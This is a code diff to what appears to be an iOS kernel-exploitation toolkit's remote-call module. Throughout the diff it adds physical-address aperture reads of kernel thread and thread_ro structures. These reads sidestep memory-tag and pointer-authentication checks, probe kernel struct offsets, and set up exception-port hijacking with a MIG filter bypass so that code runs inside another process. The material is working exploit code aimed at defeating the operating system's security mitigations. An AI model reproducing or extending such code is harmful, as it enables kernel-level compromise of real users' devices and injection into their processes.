@@ -72,6 +72,8 @@ extern kern_return_t mach_vm_deallocate(task_t task, mach_vm_address_t address, 
 static uint64_t rc_plain_kernel_ptr(uint64_t v);  // defined below (canonical projection)
 static uint64_t rc_canonical_from_raw44(uint64_t v);  // defined below (PAC'd stored ptr -> canonical VA)
 uint64_t rc_tro_tagged_from_raw(uint64_t v);  // defined below (thread_ro tagged deref form; exported: single source)
+uint64_t rc_tro_read64(uint64_t troRaw, uint64_t off);  // defined below (#160 PA-aperture tro read; exported)
+uint64_t rc_thread_read64(uint64_t threadVA, uint64_t off);  // defined below (#160 PA-aperture thread read; exported)
 static uint64_t rc_retag_thread_entry(uint64_t v);  // defined below (queue-entry IRG retag)
 
 uint64_t g_RC_targetProcOverride = 0;
@@ -3145,7 +3147,7 @@ static bool rc_validate_target_thread(uint64_t thread, uint64_t expectTask)
 {
     if (!is_kaddr_valid(thread)) return false;
     if (ksafe_available() && !kaddr_is_mapped(thread, 8)) return false;
-    if (!is_kaddr_valid(thread_get_t_tro(thread))) return false;   // sanity field
+    if (!rc_thread_read64(thread, off_thread_t_tro)) return false;   // sanity field (#160: PA read; presented tro form is 0 on device)
     return rc_plain_kernel_ptr(thread_get_task(thread)) == rc_plain_kernel_ptr(expectTask);  // re-read owner (tag-insensitive)
 }
 
@@ -3527,20 +3529,20 @@ static RcSyntheticThreadState rc_thread_owner_state(uint64_t thread, uint64_t ta
     RcSyntheticThreadState result = RC_SYNTH_UNKNOWN;
     krw_set_nonfatal(true);
     uint64_t tro = 0, owner = 0;
-    if (early_kread_checked(thread + off_thread_t_tro, &tro, sizeof(tro))) {
-        tro = rc_tro_tagged_from_raw(tro);
-        if (!is_kaddr_valid(tro)) {
+    // #160: PA-aperture reads -- the presented tro form is 0 on device
+    // (rc_tro_tagged_from_raw unarmed) and canonical tro derefs are
+    // funnel-refused; PA reads need no presentation at all.
+    tro = rc_thread_read64(thread, off_thread_t_tro);
+    if (tro) {
+        RcKsafeRegion troRegion = rc_ksafe_region(rc_canonical_from_raw44(tro), off_thread_ro_tro_task + 8);
+        if (troRegion == RC_KS_UNKNOWN) {
+            result = RC_SYNTH_UNKNOWN;
+        } else if (troRegion == RC_KS_UNMAPPED) {
             result = RC_SYNTH_GONE;
         } else {
-            RcKsafeRegion troRegion = rc_ksafe_region(tro, off_thread_ro_tro_task + 8);
-            if (troRegion == RC_KS_UNKNOWN) {
-                result = RC_SYNTH_UNKNOWN;
-            } else if (troRegion == RC_KS_UNMAPPED) {
-                result = RC_SYNTH_GONE;
-            } else if (early_kread_checked(tro + off_thread_ro_tro_task,
-                                           &owner, sizeof(owner))) {
-                result = owner == task ? RC_SYNTH_ALIVE : RC_SYNTH_GONE;
-            }
+            owner = rc_tro_read64(tro, off_thread_ro_tro_task);
+            if (owner)
+                result = rc_plain_kernel_ptr(owner) == rc_plain_kernel_ptr(task) ? RC_SYNTH_ALIVE : RC_SYNTH_GONE;
         }
     }
     krw_set_nonfatal(false);
@@ -4729,6 +4731,39 @@ static bool rc_pa_for_canon(uint64_t canonVA, uint64_t *paOut) {
     return true;
 }
 
+// PA-aperture 64-bit read of (va + off) without presenting va to the
+// carrier (#160): canonical thread/tro VAs are funnel-refused in the
+// GEN window and stored forms fault when their tag nibble is stale,
+// but the PA is translation-only and the aperture data read needs no
+// tag. Used for thread.t_tro and thread_ro field reads on the init /
+// session path, where every access is a read (tro is never written).
+static bool rc_read64_via_pa(uint64_t va, uint64_t off, uint64_t *out) {
+    if (!out) return false;
+    uint64_t canon = rc_canonical_from_raw44(va);
+    if (!canon) return false;
+    uint64_t pa = 0;
+    if (!rc_pa_for_canon(canon, &pa)) return false;
+    uint64_t v = 0;
+    if (!krw_aperture_read_pa(pa + off, &v, sizeof(v))) return false;
+    *out = v;
+    return true;
+}
+
+// Exported (#160): tro field read from a raw t_tro value (any form:
+// canonical, stored, or PAC-signed) via PA aperture. 0 on failure.
+uint64_t rc_tro_read64(uint64_t troRaw, uint64_t off) {
+    uint64_t v = 0;
+    return rc_read64_via_pa(troRaw, off, &v) ? v : 0;
+}
+
+// Exported (#160): thread field read via PA aperture (dummy/self
+// thread VAs are canonical and funnel-refused in-window; PA reads
+// bypass the tag/presentation problem entirely for read-only fields).
+uint64_t rc_thread_read64(uint64_t threadVA, uint64_t off) {
+    uint64_t v = 0;
+    return rc_read64_via_pa(threadVA, off, &v) ? v : 0;
+}
+
 static bool rc_irg_tag_at(int form, int rule, uint64_t canonVA, uint64_t elemPA,
                           uint32_t elemsize, uint32_t hdr, uint32_t epp,
                           uint8_t *tagOut) {
@@ -5601,10 +5636,10 @@ static bool rc_stored_thread_belongs(uint64_t thread, uint64_t task) {
     if (troS && krw_tro_zone_elemsize &&
         rc_pa_for_canon(rc_canonical_from_raw44(troS), &troPA) &&
         ((troPA & 0x3fffULL) % krw_tro_zone_elemsize) == 0) {
-        uint64_t ttask = kread64(troS + off_thread_ro_tro_task);
+        uint64_t ttask = rc_tro_read64(troS, off_thread_ro_tro_task);
         if (ttask)
             return rc_plain_kernel_ptr(ttask) == rc_plain_kernel_ptr(task);
-        return true;  // owner deref refused; tro plausibility stands
+        return true;  // owner PA-read refused; tro plausibility stands
     }
     return false;
 }
@@ -6558,7 +6593,14 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // rc_canonical_from_raw44). The hard fail moves below the +/-8
     // discriminator: a wrong configured offset must reach the probe,
     // not bail here.
-    uint64_t dummyTroRaw = kread64(dummyThreadAddr + off_thread_t_tro);
+    // #160: dummyThreadAddr is canonical (port-kobject form) and its
+    // kreads are funnel-refused in-window (dummyTroRaw=0 on device),
+    // which hard-failed init at the troOk check below before the walk
+    // ever ran. Read t_tro / tro fields via PA aperture instead; troOk
+    // is the PA-validated owner match. The rc_learn_tro_tag call is
+    // dropped: its per-element IRG model is refuted (#159) and arming
+    // it would activate wrong-tag presentations in rc_tro_tagged_from_raw.
+    uint64_t dummyTroRaw = rc_thread_read64(dummyThreadAddr, off_thread_t_tro);
     {
         static int dummyTroLogs = 0;
         if (dummyTroLogs++ < 4) {
@@ -6568,54 +6610,48 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             fflush(stdout);
         }
     }
-    rc_learn_tro_tag(rc_canonical_from_raw44(dummyTroRaw));
     uint64_t dummyThreadTro = rc_tro_tagged_from_raw(dummyTroRaw);
-    bool troOk = is_kaddr_valid(dummyThreadTro);
-    if (troOk)
-    RC_DEBUG("[%s:%d] dummyThreadTro=%#llx\n",
-             __FUNCTION__, __LINE__, dummyThreadTro);
-    {   // t_tro discriminator: XNU main tally (machine@248+264, then
-        // state/sched/.../saved-union72/mach_exc-union24 -> task_threads
-        // queue_chain immediately before t_tro, thread.h:784-790) puts
-        // t_tro at thread+0x420 on 24A446, but twin profile blocks and
-        // the terminus 24a94425 row disagree by +/-8 and cannot all be
-        // right (t_tro->ast segment is map8+handoff8+wait_timer8+
-        // active2+armed1+pad1+bitfields4+ast4 = t_tro+40). The dummy
-        // thread is a known thread of selfTask: t_tro is valid iff
-        // tro_task(+0x28) canonical-matches selfTask. Probe +/-8
-        // candidates and adopt the unique match (tt_next = t_tro-16).
+    bool troOk = false;
+    {   // t_tro discriminator (PA-read version): t_tro is valid iff
+        // tro_task(+0x28) canonical-matches selfTask (the dummy thread
+        // is a known thread of selfTask). Probe +/-8 candidates and
+        // adopt the unique match (tt_next = t_tro-16).
         static int troProbeLogs = 0;
         uint64_t wantTask = rc_plain_kernel_ptr(selfTask);
         uint32_t cur = off_thread_t_tro;
-        uint64_t curTroTask = troOk ? rc_plain_kernel_ptr(kread64(dummyThreadTro + off_thread_ro_tro_task)) : 0;
-        if (!troOk || curTroTask != wantTask) {
+        uint64_t curTroTask = dummyTroRaw ? rc_plain_kernel_ptr(rc_tro_read64(dummyTroRaw, off_thread_ro_tro_task)) : 0;
+        if (dummyTroRaw && curTroTask && curTroTask == wantTask) {
+            troOk = true;
+        } else {
             const uint32_t cands[6] = {0x408, 0x410, 0x418, 0x420, 0x428, 0x430};
             for (int ci = 0; ci < 6; ci++) {
-                uint64_t tro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + cands[ci]));
-                if (!is_kaddr_valid(tro)) continue;
-                uint64_t back = rc_plain_kernel_ptr(kread64(tro + off_thread_ro_tro_task));
+                uint64_t troRaw = rc_thread_read64(dummyThreadAddr, cands[ci]);
+                if (!troRaw) continue;
+                uint64_t back = rc_plain_kernel_ptr(rc_tro_read64(troRaw, off_thread_ro_tro_task));
                 if (troProbeLogs++ < 12) {
                     printf("[RC] t_tro probe off=0x%x tro=%#llx tro_task=%#llx want=%#llx match=%d\n",
-                           cands[ci], (unsigned long long)tro, (unsigned long long)back,
+                           cands[ci], (unsigned long long)troRaw, (unsigned long long)back,
                            (unsigned long long)wantTask, (int)(back == wantTask));
                     fflush(stdout);
                 }
-                if (back == wantTask) {
+                if (back && back == wantTask) {
                     // tt_next = t_tro - 16: task_threads queue_chain(16)
                     // immediately precedes t_tro (no t_task on arm64).
                     printf("[RC] t_tro discriminator: adopting 0x%x (was 0x%x), tt_next=0x%x\n",
                            cands[ci], cur, cands[ci] - 16);
                     off_thread_t_tro = cands[ci];
                     off_thread_task_threads_next = cands[ci] - 16;
+                    dummyTroRaw = troRaw;
+                    dummyThreadTro = rc_tro_tagged_from_raw(dummyTroRaw);
+                    troOk = true;
                     break;
                 }
             }
         }
     }
-    // Refresh at the (possibly adopted) offset; hard-fail only now.
-    dummyThreadTro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + off_thread_t_tro));
-    troOk = is_kaddr_valid(dummyThreadTro);
     if (troOk)
+    RC_DEBUG("[%s:%d] dummyThreadTro=%#llx\n",
+             __FUNCTION__, __LINE__, dummyThreadTro);
     if (!troOk) {
         printf("[%s:%d] dummy thread tro invalid %#llx\n",
                __FUNCTION__, __LINE__, dummyThreadTro);
@@ -6736,7 +6772,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         remote_call_note_init_failure(RemoteCallInitFailureLocalThread, targetPid);
         return -1;
     }
-    uint32_t selfThreadCtid = kread32(selfThreadAddr + off_thread_ctid);
+    uint32_t selfThreadCtid = (uint32_t)rc_thread_read64(selfThreadAddr, off_thread_ctid);  // #160: canonical self thread VA is funnel-refused
     RC_DEBUG("[%s:%d] selfThreadAddr=%#llx selfThreadCtid=%#x\n",
              __FUNCTION__, __LINE__, selfThreadAddr, selfThreadCtid);
     mach_port_deallocate(mach_task_self_, threadSelf);
@@ -7581,7 +7617,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         pthread_create_suspended_np(&dummyThread, NULL, (void *(*)(void *))dummyFunc, NULL);
         g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
         g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
-        g_RC_dummyThreadTro  = rc_tro_tagged_from_raw(kread64(g_RC_dummyThreadAddr + off_thread_t_tro));
+        g_RC_dummyThreadTro  = rc_tro_tagged_from_raw(rc_thread_read64(g_RC_dummyThreadAddr, off_thread_t_tro));  // #160 PA read
         sleep(1);
         if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
             if(useMigFilterBypass)
